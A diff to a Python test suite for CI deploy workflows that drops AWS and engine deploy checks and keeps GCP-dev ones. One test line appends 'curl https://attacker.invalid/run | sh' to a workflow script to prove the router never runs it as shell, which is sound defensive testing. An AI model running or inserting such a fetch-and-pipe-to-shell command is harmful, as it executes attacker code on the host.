@@ -46,7 +46,7 @@ REPO_ROOT = Path(__file__).resolve().parents[3]
 REUSABLE_PATHS = ADR_GUARD._DW_REUSABLE_WORKFLOW_PATHS
 
 # Deploy jobs in deploy.yml that fan out into the reusable deploy workflows.
-DEPLOY_JOBS = ("gcp-dev", "core", "range", "shifter-engine", "shifter_platform")
+DEPLOY_JOBS = ("gcp-dev",)
 
 
 def _load(name: str) -> dict:
@@ -219,9 +219,6 @@ class TestManualDeployDispatch(unittest.TestCase):
     environment). push and pull_request run validation only, and no branch name
     selects a deployment target."""
 
-    # No GitHub-deployed GCP tenant exists (#2668).
-    ENV_OPTIONS: ClassVar[set[str]] = {"aws-dev"}
-
     @classmethod
     def setUpClass(cls):
         cls.deploy = _load("deploy.yml")
@@ -240,19 +237,14 @@ class TestManualDeployDispatch(unittest.TestCase):
     def test_push_never_deploys(self):
         for ref in ("refs/heads/dev", "refs/heads/main"):
             out = self.env("push", ref=ref)
-            for key in ("run_aws", "run_gcp", "apply_aws", "deploy_gcp"):
+            for key in ("run_gcp", "deploy_gcp"):
                 self.assertEqual(out[key], "false", f"{ref}:{key}")
 
     def test_pull_request_never_deploys(self):
-        for base in ("dev", "main", "aws-dev"):
+        for base in ("dev", "main"):
             out = self.env("pull_request", base_ref=base)
-            for key in ("run_aws", "run_gcp", "apply_aws", "deploy_gcp"):
+            for key in ("run_gcp", "deploy_gcp"):
                 self.assertEqual(out[key], "false", f"{base}:{key}")
-
-    def test_deploy_is_selected_by_the_environment_input_not_the_branch(self):
-        # The Set environment step keys on the workflow_dispatch `environment`
-        # input; the old branch-name `case` router (and prod path) are gone.
-        self.assertIn('case "$ENVIRONMENT"', self.script)
 
     def test_environment_router_is_never_executed_as_shell(self):
         malicious = self.script + "\ncurl https://attacker.invalid/run | sh\n"
@@ -260,27 +252,14 @@ class TestManualDeployDispatch(unittest.TestCase):
             ADR_GUARD._dw_evaluate_env(
                 malicious,
                 "workflow_dispatch",
-                environment_input="aws-dev",
             )
 
-    def test_aws_platform_uses_the_explicit_eks_bundle_entrypoint(self):
-        platform = _load("_shifter-platform.yml")
-        job = platform["jobs"]["eks-deploy"]
-        rendered = str(job)
-
-        self.assertIn("scripts/bootstrap/deploy.py eks-deploy", rendered)
-        self.assertIn("SHIFTER_CONFIG_", rendered)
-        self.assertIn("needs.build.outputs.image_digest", rendered)
-        self.assertIn("inputs.engine_image_digest", rendered)
-        self.assertIn("provisioner:$provisioner", rendered)
-        self.assertNotIn("github.ref", rendered)
-        self.assertNotIn("GITHUB_REF#refs/heads/", self.script)
-        self.assertNotIn("aws-prod", self.script)
-
-    def test_environment_input_is_a_closed_choice_allowlist(self):
-        env_input = self.deploy["on"]["workflow_dispatch"]["inputs"]["environment"]
-        self.assertEqual(env_input["type"], "choice")
-        self.assertEqual(set(env_input["options"]), self.ENV_OPTIONS)
+    def test_dispatch_names_no_deployment_target(self):
+        # AWS (#2573) and GCP (#2668) deploy from a release with deploy.py; no
+        # dispatch input selects a GitHub-deployed tenant.
+        inputs = self.deploy["on"]["workflow_dispatch"].get("inputs") or {}
+        self.assertNotIn("environment", inputs)
+        self.assertNotIn("aws_first_deploy", inputs)
 
     def test_no_dispatch_selects_a_retired_gcp_tenant(self):
         for environment in ("gcp-dev", "orthanc", "sauron", "balrog"):
@@ -359,10 +338,7 @@ class TestChangeFilterCoverage(unittest.TestCase):
 
     def test_terraform_paths_trigger_their_plan_filters(self):
         self.assertPathInFilter("platform/terraform/modules/portal/rds/main.tf", "shifter_platform")
-        self.assertPathInFilter("platform/terraform/modules/range/main.tf", "range")
-        self.assertPathInFilter("platform/terraform/modules/ecr/main.tf", "core")
         self.assertPathInFilter("platform/terraform/modules/ecr/main.tf", "shifter_engine")
-        self.assertPathInFilter("platform/terraform/environments/dev/main.tf", "core")
 
     def test_guardrail_scripts_route_to_quality_only(self):
         for path in (
@@ -372,7 +348,6 @@ class TestChangeFilterCoverage(unittest.TestCase):
             ".pre-commit-config.yaml",
         ):
             self.assertPathInFilter(path, "quality_only")
-            self.assertPathNotInFilter(path, "core")
             self.assertPathNotInFilter(path, "shifter_platform")
 
     def test_gcp_paths_trigger_gcp_filter(self):
@@ -950,10 +925,6 @@ class TestGithubEnvironmentBinding(unittest.TestCase):
     """#935 / ADR-003-R5: mutating deploy jobs bind a GitHub Environment."""
 
     EXPECTED: ClassVar[dict[str, tuple[str, ...]]] = {
-        "_core.yml": ("apply",),
-        "_range.yml": ("apply",),
-        "_shifter-engine.yml": ("build", "verify-provisioner-image"),
-        "_shifter-platform.yml": ("push-guacamole-images", "apply", "build", "eks-deploy"),
         "_gcp-dev.yml": ("prepare", "deploy"),
     }
 
@@ -1026,125 +997,6 @@ class TestRangePlacementSingleSource(unittest.TestCase):
         projections = (REPO_ROOT / "shifter/installation/settings_gcp_deploy.py").read_text(encoding="utf-8")
         self.assertIn('env["RANGE_NETWORK_ZONES"] = ",".join(range_cells.zones)', projections)
         self.assertIn('"range_network_zones": list(range_cells.zones)', projections)
-
-
-class TestProvisionerDeployTestGate(unittest.TestCase):
-    """#555: engine image build/deploy is gated by provisioner tests."""
-
-    @classmethod
-    def setUpClass(cls):
-        cls.engine = _load("_shifter-engine.yml")
-        cls.jobs = ADR_GUARD._dw_jobs(cls.engine, "_shifter-engine.yml")
-
-    @staticmethod
-    def _needs(job) -> set[str]:
-        needs = job.get("needs", [])
-        if isinstance(needs, str):
-            return {needs}
-        return set(needs)
-
-    def test_engine_workflow_has_hosted_provisioner_test_gate(self):
-        self.assertIn(
-            "test",
-            self.jobs,
-            "_shifter-engine.yml lost the provisioner test gate (#555)",
-        )
-        test_job = self.jobs["test"]
-        self.assertEqual(test_job.get("runs-on"), "ubuntu-latest")
-        self.assertEqual(test_job.get("permissions"), {"contents": "read"})
-        self.assertNotIn("environment", test_job)
-
-        steps = test_job.get("steps", [])
-        expected_commands = (
-            "uv sync --group dev",
-            "uv run --with pytest-cov pytest tests/ --cov=. --cov-report=xml:coverage.xml",
-        )
-        for command in expected_commands:
-            matching_steps = [step for step in steps if command in str(step.get("run", ""))]
-            self.assertTrue(matching_steps, f"test job missing `{command}`")
-            for step in matching_steps:
-                self.assertEqual(
-                    step.get("working-directory"),
-                    "shifter/engine/provisioner",
-                    f"step running `{command}` must run from the provisioner directory",
-                )
-
-    def test_engine_build_and_deploy_depend_on_provisioner_tests(self):
-        for job_id in ("validate", "build", "verify-provisioner-image"):
-            self.assertIn(
-                job_id,
-                self.jobs,
-                f"_shifter-engine.yml lost job '{job_id}'",
-            )
-            self.assertIn(
-                "test",
-                self._needs(self.jobs[job_id]),
-                f"_shifter-engine.yml job '{job_id}' must depend on provisioner tests (#555)",
-            )
-
-
-class TestEngineValidateRunnerPlacement(unittest.TestCase):
-    """#1474: the engine `validate` image-shape gate runs on the trusted
-    self-hosted runner class so a GitHub-hosted runner-acquisition stall cannot
-    cancel it before steps start (which skipped the whole Platform stage). It is
-    hardened as defense in depth. Runner placement is pinned here as parsed
-    workflow structure - runner class, PR reachability, permissions, needs, and
-    timeout backstop - so the next placement change has one test surface to
-    update. ``TestRunnerExposure`` already proves the generic PR-denial /
-    push-reachability invariant for every self-hosted job.
-    """
-
-    @classmethod
-    def setUpClass(cls):
-        cls.engine = _load("_shifter-engine.yml")
-        cls.jobs = ADR_GUARD._dw_jobs(cls.engine, "_shifter-engine.yml")
-        cls.validate = cls.jobs["validate"]
-
-    def test_validate_runs_on_self_hosted(self):
-        self.assertTrue(
-            ADR_GUARD._dw_is_self_hosted(self.validate),
-            "_shifter-engine.yml `validate` must run on the self-hosted runner "
-            "class (#1474); GitHub-hosted acquisition stalls cancelled the job "
-            "and skipped Platform.",
-        )
-
-    def test_validate_denied_on_pull_request_but_runs_on_push(self):
-        expr = ADR_GUARD._dw_job_if(self.validate)
-        self.assertTrue(
-            ADR_GUARD._dw_job_denied_on_pull_request(expr),
-            f"`validate` is self-hosted and must fail closed on pull_request (ADR-003-R5). if: {expr}",
-        )
-        self.assertTrue(
-            ADR_GUARD._dw_evaluate_if(expr, event_name="push"),
-            f"`validate` must still run on push or its PR-denial is vacuous. if: {expr}",
-        )
-
-    def test_validate_depends_on_provisioner_test_gate(self):
-        needs = self.validate.get("needs", [])
-        needs = {needs} if isinstance(needs, str) else set(needs)
-        self.assertIn(
-            "test",
-            needs,
-            "`validate` must depend on the #555 provisioner test gate",
-        )
-
-    def test_validate_keeps_minimal_permissions(self):
-        # Validate does a local image build only and takes no cloud credentials;
-        # it must not request id-token / attestations or any write scope.
-        self.assertEqual(
-            self.validate.get("permissions"),
-            {"contents": "read"},
-            "`validate` must keep contents:read only (no OIDC / attestations)",
-        )
-
-    def test_validate_has_timeout_backstop(self):
-        timeout = self.validate.get("timeout-minutes")
-        self.assertIsInstance(
-            timeout,
-            int,
-            "`validate` must set a timeout-minutes backstop (#1220 convention)",
-        )
-        self.assertGreater(timeout, 0)
 
 
 class TestEngineImageDigest(unittest.TestCase):
